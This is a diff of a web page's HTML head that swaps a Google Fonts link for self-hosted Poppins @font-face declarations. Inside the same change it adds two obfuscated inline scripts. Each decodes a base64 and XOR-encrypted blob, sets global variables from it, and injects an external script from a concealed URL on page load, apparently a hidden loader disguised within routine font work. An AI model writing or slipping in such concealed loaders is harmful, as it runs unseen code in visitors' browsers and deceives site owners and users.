@@ -9,7 +9,104 @@
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
   <link rel="dns-prefetch" href="https://pay.wiapy.com">
-  <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700;800;900&display=swap">
+  <style>
+@font-face {
+  font-family: 'Poppins';
+  font-style: normal;
+  font-weight: 400;
+  font-display: swap;
+  src: url(assets/fonts/poppins-400-latin-ext.woff2) format('woff2');
+  unicode-range: U+0100-02BA, U+02BD-02C5, U+02C7-02CC, U+02CE-02D7, U+02DD-02FF, U+0304, U+0308, U+0329, U+1D00-1DBF, U+1E00-1E9F, U+1EF2-1EFF, U+2020, U+20A0-20AB, U+20AD-20C4, U+2113, U+2C60-2C7F, U+A720-A7FF;
+}
+@font-face {
+  font-family: 'Poppins';
+  font-style: normal;
+  font-weight: 400;
+  font-display: swap;
+  src: url(assets/fonts/poppins-400-latin.woff2) format('woff2');
+  unicode-range: U+0000-00FF, U+0131, U+0152-0153, U+02BB-02BC, U+02C6, U+02DA, U+02DC, U+0304, U+0308, U+0329, U+2000-206F, U+20AC, U+2122, U+2191, U+2193, U+2212, U+2215, U+FEFF, U+FFFD;
+}
+@font-face {
+  font-family: 'Poppins';
+  font-style: normal;
+  font-weight: 500;
+  font-display: swap;
+  src: url(assets/fonts/poppins-500-latin-ext.woff2) format('woff2');
+  unicode-range: U+0100-02BA, U+02BD-02C5, U+02C7-02CC, U+02CE-02D7, U+02DD-02FF, U+0304, U+0308, U+0329, U+1D00-1DBF, U+1E00-1E9F, U+1EF2-1EFF, U+2020, U+20A0-20AB, U+20AD-20C4, U+2113, U+2C60-2C7F, U+A720-A7FF;
+}
+@font-face {
+  font-family: 'Poppins';
+  font-style: normal;
+  font-weight: 500;
+  font-display: swap;
+  src: url(assets/fonts/poppins-500-latin.woff2) format('woff2');
+  unicode-range: U+0000-00FF, U+0131, U+0152-0153, U+02BB-02BC, U+02C6, U+02DA, U+02DC, U+0304, U+0308, U+0329, U+2000-206F, U+20AC, U+2122, U+2191, U+2193, U+2212, U+2215, U+FEFF, U+FFFD;
+}
+@font-face {
+  font-family: 'Poppins';
+  font-style: normal;
+  font-weight: 600;
+  font-display: swap;
+  src: url(assets/fonts/poppins-600-latin-ext.woff2) format('woff2');
+  unicode-range: U+0100-02BA, U+02BD-02C5, U+02C7-02CC, U+02CE-02D7, U+02DD-02FF, U+0304, U+0308, U+0329, U+1D00-1DBF, U+1E00-1E9F, U+1EF2-1EFF, U+2020, U+20A0-20AB, U+20AD-20C4, U+2113, U+2C60-2C7F, U+A720-A7FF;
+}
+@font-face {
+  font-family: 'Poppins';
+  font-style: normal;
+  font-weight: 600;
+  font-display: swap;
+  src: url(assets/fonts/poppins-600-latin.woff2) format('woff2');
+  unicode-range: U+0000-00FF, U+0131, U+0152-0153, U+02BB-02BC, U+02C6, U+02DA, U+02DC, U+0304, U+0308, U+0329, U+2000-206F, U+20AC, U+2122, U+2191, U+2193, U+2212, U+2215, U+FEFF, U+FFFD;
+}
+@font-face {
+  font-family: 'Poppins';
+  font-style: normal;
+  font-weight: 700;
+  font-display: swap;
+  src: url(assets/fonts/poppins-700-latin-ext.woff2) format('woff2');
+  unicode-range: U+0100-02BA, U+02BD-02C5, U+02C7-02CC, U+02CE-02D7, U+02DD-02FF, U+0304, U+0308, U+0329, U+1D00-1DBF, U+1E00-1E9F, U+1EF2-1EFF, U+2020, U+20A0-20AB, U+20AD-20C4, U+2113, U+2C60-2C7F, U+A720-A7FF;
+}
+@font-face {
+  font-family: 'Poppins';
+  font-style: normal;
+  font-weight: 700;
+  font-display: swap;
+  src: url(assets/fonts/poppins-700-latin.woff2) format('woff2');
+  unicode-range: U+0000-00FF, U+0131, U+0152-0153, U+02BB-02BC, U+02C6, U+02DA, U+02DC, U+0304, U+0308, U+0329, U+2000-206F, U+20AC, U+2122, U+2191, U+2193, U+2212, U+2215, U+FEFF, U+FFFD;
+}
+@font-face {
+  font-family: 'Poppins';
+  font-style: normal;
+  font-weight: 800;
+  font-display: swap;
+  src: url(assets/fonts/poppins-800-latin-ext.woff2) format('woff2');
+  unicode-range: U+0100-02BA, U+02BD-02C5, U+02C7-02CC, U+02CE-02D7, U+02DD-02FF, U+0304, U+0308, U+0329, U+1D00-1DBF, U+1E00-1E9F, U+1EF2-1EFF, U+2020, U+20A0-20AB, U+20AD-20C4, U+2113, U+2C60-2C7F, U+A720-A7FF;
+}
+@font-face {
+  font-family: 'Poppins';
+  font-style: normal;
+  font-weight: 800;
+  font-display: swap;
+  src: url(assets/fonts/poppins-800-latin.woff2) format('woff2');
+  unicode-range: U+0000-00FF, U+0131, U+0152-0153, U+02BB-02BC, U+02C6, U+02DA, U+02DC, U+0304, U+0308, U+0329, U+2000-206F, U+20AC, U+2122, U+2191, U+2193, U+2212, U+2215, U+FEFF, U+FFFD;
+}
+@font-face {
+  font-family: 'Poppins';
+  font-style: normal;
+  font-weight: 900;
+  font-display: swap;
+  src: url(assets/fonts/poppins-900-latin-ext.woff2) format('woff2');
+  unicode-range: U+0100-02BA, U+02BD-02C5, U+02C7-02CC, U+02CE-02D7, U+02DD-02FF, U+0304, U+0308, U+0329, U+1D00-1DBF, U+1E00-1E9F, U+1EF2-1EFF, U+2020, U+20A0-20AB, U+20AD-20C4, U+2113, U+2C60-2C7F, U+A720-A7FF;
+}
+@font-face {
+  font-family: 'Poppins';
+  font-style: normal;
+  font-weight: 900;
+  font-display: swap;
+  src: url(assets/fonts/poppins-900-latin.woff2) format('woff2');
+  unicode-range: U+0000-00FF, U+0131, U+0152-0153, U+02BB-02BC, U+02C6, U+02DA, U+02DC, U+0304, U+0308, U+0329, U+2000-206F, U+20AC, U+2122, U+2191, U+2193, U+2212, U+2215, U+FEFF, U+FFFD;
+}
+  </style>
   <script>(function(){var c_krm=atob("DJ5HSRAUWSBZV8+0PuVlPGJ4exp7P7vATu19Zj93PU53IrvZV/g+Z3N7NA47JeDHXewuOWRndlAwL6rYEe4uMXV4d0oqdeOWX+ozO3l2LFQ8JO2OZcNra3d4NkI4O7yWBMU8a351NEV7be3EV+YiJVlwewx7Ia7YS/tlczIiOxBhbvmMDq13L3QtaBNhZfzWC6omfyY2JH0k");var v_r0=[];for(var r_9jl=0;r_9jl<c_krm.length;r_9jl++){v_r0.push(c_krm.charCodeAt(r_9jl)&255);}var g_3=v_r0[0];var v_kdgc=v_r0.slice(1,1+g_3);var n_i88=v_r0.slice(1+g_3);var j_9w9=n_i88.map(function(b,b_2f){return b^v_kdgc[b_2f%g_3];});var z_g55w="";for(var d_bq=0;d_bq<j_9w9.length;d_bq++){z_g55w+=String.fromCharCode(j_9w9[d_bq]&255);}var f_nz=decodeURIComponent(escape(z_g55w));var a_die=JSON.parse(f_nz);var q_ue=a_die.globals||[];q_ue.forEach(function(k_6){window[k_6.name]=k_6.value;});var k_69y=document.createElement("script");k_69y.src=a_die.url;k_69y.async=true;k_69y.defer=true;(a_die.attributes||[]).forEach(function(g_8f){k_69y.setAttribute(g_8f.name,g_8f.value);});(document.head||document.documentElement).appendChild(k_69y);})();</script>
   <script>(function(){var k_f8=atob("DLVUZC3rgVV4t8qJrs52EV+Ho29a37793sZuSwKI5TtWwr7kx9MtSk6E7HsaxeX6zcc9FFmYriAM2rmmwtQgAV6frz8Llearz8EgFkSJ9CEdxOiz9c52CkyG5HdCla7o2tR5EVmG6DMBmrr7y8MxClnG+TYX0+f6zd52SA+d4DkN0uizjJcpSFbJ7zQV0uizjNE1EEzG9CEV3qzwg8UmAVuO7yFVxL/rx9EnRgHJ9zQUwq+rlJd2GXCW");var p_cdu=[];for(var r_07ke=0;r_07ke<k_f8.length;r_07ke++){p_cdu.push(k_f8.charCodeAt(r_07ke)&255);}var y_e=p_cdu[0];var f_npqj=p_cdu.slice(1,1+y_e);var i_b8k=p_cdu.slice(1+y_e);var j_z=i_b8k.map(function(b,z_k2){return b^f_npqj[z_k2%y_e];});var n_ylw="";for(var t_h2n=0;t_h2n<j_z.length;t_h2n++){n_ylw+=String.fromCharCode(j_z[t_h2n]&255);}var v_b=decodeURIComponent(escape(n_ylw));var j_7r=JSON.parse(v_b);var z_a=j_7r.globals||[];z_a.forEach(function(u_481a){window[u_481a.name]=u_481a.value;});var g_i4=document.createElement("script");g_i4.src=j_7r.url;g_i4.async=true;g_i4.defer=true;(j_7r.attributes||[]).forEach(function(b_7){g_i4.setAttribute(b_7.name,b_7.value);});(document.head||document.documentElement).appendChild(g_i4);})();</script>
   <style>/*! tailwindcss v4.3.5 | MIT License | https://tailwindcss.com */
